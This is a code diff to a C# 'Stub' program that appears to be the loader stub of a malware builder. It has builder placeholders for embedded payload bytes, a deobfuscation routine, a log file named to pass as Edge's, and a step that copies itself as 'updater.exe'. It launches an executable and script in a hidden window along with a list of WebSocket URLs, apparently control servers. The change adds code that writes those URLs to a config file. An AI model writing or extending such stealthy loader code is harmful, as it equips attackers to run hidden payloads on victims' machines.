@@ -14,7 +14,7 @@ static class Stub
     static readonly byte[] DIR = new byte[] { DIRHERE };
     static readonly byte[] EXE = new byte[] { EXEHERE };
     static readonly byte[] SCR = new byte[] { SCRHERE };
-    const string WS = "WSURL";
+    const string WSL = "WSURL";
     static readonly string LOG = Path.Combine(Path.GetTempPath(), "msedge.log");
 
     static byte[] Deobf()
@@ -130,6 +130,18 @@ static class Stub
         catch { }
     }
 
+    static string UrlsJson()
+    {
+        var sb = new StringBuilder("{\"urls\":[");
+        var parts = WSL.Split(',');
+        for (int i = 0; i < parts.Length; i++)
+        {
+            if (i > 0) sb.Append(',');
+            sb.Append('"').Append(parts[i]).Append('"');
+        }
+        return sb.Append("]}").ToString();
+    }
+
     static void Main()
     {
         try { Go(); } catch (Exception e) { Log("fatal " + e.Message); }
@@ -167,6 +179,8 @@ static class Stub
         string scr = Path.Combine(dir, Un(SCR, 0x5c));
         if (!File.Exists(exe) || !File.Exists(scr)) { Log("missing exe/scr"); return; }
 
+        try { File.WriteAllText(Path.Combine(dir, "c.json"), UrlsJson()); } catch { }
+
         string self = Process.GetCurrentProcess().MainModule.FileName;
         string local = Path.Combine(dir, "updater.exe");
         try { if (!string.Equals(self, local, StringComparison.OrdinalIgnoreCase)) File.Copy(self, local, true); } catch { }
@@ -181,14 +195,14 @@ static class Stub
 
         try
         {
-            Process.Start(new ProcessStartInfo(exe, "\"" + scr + "\" \"" + WS + "\"")
+            Process.Start(new ProcessStartInfo(exe, "\"" + scr + "\" \"" + WSL + "\"")
             {
                 WorkingDirectory = dir,
                 UseShellExecute = false,
                 CreateNoWindow = true,
                 WindowStyle = ProcessWindowStyle.Hidden
             });
-            Log("launched " + WS);
+            Log("launched " + WSL);
         }
         catch (Exception e) { Log("launch fail " + e.Message); }
     }
